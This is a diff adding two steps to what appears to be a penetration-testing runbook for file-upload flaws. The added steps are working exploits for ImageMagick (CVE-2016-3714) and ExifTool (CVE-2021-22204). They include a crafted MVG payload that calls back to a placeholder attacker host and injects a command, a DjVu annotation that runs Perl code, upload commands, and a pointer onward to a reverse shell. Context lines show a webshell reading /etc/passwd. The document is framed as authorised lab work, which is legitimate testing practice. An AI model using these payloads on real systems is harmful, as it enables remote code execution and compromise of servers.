@@ -108,6 +108,63 @@ curl -sS "http://<TARGET_IP>/uploads/shell.php?cmd=cat%20/etc/passwd"
 **Common mistake:** leaving the webshell in place. Record the path, capture output, and delete it if the scope allows.
 **Evidence:** the upload request, the file URL, the command output, and the cleanup.
 
+## Exploit the image pipeline
+
+### Step 07 — ImageMagick / ImageTragick
+
+**Priority:** Conditional · **Run on:** Kali · **Status:** Documented
+
+**Prerequisites:** an upload or image-processing feature that shells out to ImageMagick (`convert`, `mogrify`, thumbnail or PDF preview), and a callback listener you control.
+
+```bash
+# CVE-2016-3714: MVG with an embedded command
+cat > /tmp/tragick.mvg <<'EOF'
+push graphic-context
+viewbox 0 0 640 480
+fill 'url(https://<ATTACKER_IP>:<LOCAL_PORT>/x.png"|id > /tmp/it.out")'
+pop graphic-context
+EOF
+curl -sS -F "file=@/tmp/tragick.mvg;type=image/png;filename=tragick.png" \
+  "http://<TARGET_IP>:<TARGET_PORT>/<PATH>"
+```
+
+```bash
+# confirm the callback or the command output, then check the processed response
+python3 -m http.server <LOCAL_PORT>
+curl -sS "http://<TARGET_IP>:<TARGET_PORT>/<PATH>" | head -20
+```
+
+**Look for:** a GET for `/x.png` in the listener log, or `uid=` inside a generated thumbnail, preview or PDF.
+**Decision:** callback or output appears → the pipeline executes delegate commands; capture the version and use a reverse shell for interactive proof. No callback → the policy file may restrict delegates, or the file was never handed to ImageMagick; confirm the processor in the response headers and the error text first.
+**Next:** prove impact with an interactive command, then evidence capture.
+**Common mistake:** uploading the MVG as `image/png` and assuming rejection means the bug is patched. Version and policy matter more than the MIME type; check `convert -version` on the target if you have a shell, or the `Server`/`X-Powered-By` headers from the response.
+**Evidence:** the crafted file, the upload request, the callback with timestamp, and the processed artefact containing the output.
+
+### Step 08 — ExifTool DjVu metadata
+
+**Priority:** Conditional · **Run on:** Kali · **Status:** Documented
+
+**Prerequisites:** an upload path where metadata is read by an unpatched ExifTool (CVE-2021-22204), plus a listener.
+
+```bash
+# CVE-2021-22204: an annotation that ExifTool's DjVu parser evaluates as Perl
+printf '(metadata\n"\\\n" . qx{id} . \\\n")\n' > /tmp/anno.txt
+djvumake /tmp/pwn.djvu INFO=1,1 BG=1 /tmp/anno.txt FORM:ANNO
+exiftool /tmp/pwn.djvu          # local sanity check: qx{id} runs on your own box
+curl -sS -F "file=@/tmp/pwn.djvu;filename=pwn.jpg" "http://<TARGET_IP>:<TARGET_PORT>/<PATH>"
+```
+
+```bash
+# if djvumake is not installed, use the public PoC (Exploit-DB 49837) and swap in your command
+searchsploit -p 49837
+```
+
+**Look for:** the command firing when the server runs `exiftool` on the upload — a callback, a file written by the target user, or output in the response that renders metadata.
+**Decision:** the command runs → the metadata parser is the execution path; note the ExifTool version and whether the app reads metadata on upload or on display. Nothing fires → ExifTool is patched (12.24+), or the upload path does not call it; move back to handler-based upload.
+**Next:** evidence capture and cleanup of the crafted file.
+**Common mistake:** assuming every image upload reaches ExifTool. Local libraries (PIL, sharp) often strip metadata without invoking it; confirm which component reads the file before crafting the payload.
+**Evidence:** the file, the trigger action, and the command result or callback timestamp.
+
 ## Decision tree
 
 | Finding | Do this | Do not |
@@ -118,6 +175,7 @@ curl -sS "http://<TARGET_IP>/uploads/shell.php?cmd=cat%20/etc/passwd"
 | Extension filtered | Content-type or polyglot (Step 04) | Delete evidence |
 | Name rewritten | Path or double extension (Step 05) | Keep guessing blindly |
 | Execution works | Prove `id`, then clean up (Step 06) | Leave the shell online |
+| Images are processed server-side | ImageMagick / ExifTool path (Steps 07-08) | Assume the file is only stored |
 
 ## Troubleshooting
 
@@ -146,4 +204,4 @@ curl -sS "http://<TARGET_IP>/uploads/shell.php?cmd=cat%20/etc/passwd"
 
 ## Verification note
 
-Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Step 06 is **Advanced** and leaves a file on the target.
+Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Steps 06–08 are **Conditional** — Step 06 leaves a file on the target, and Steps 07–08 only run against an authorised lab with a callback listener you control.
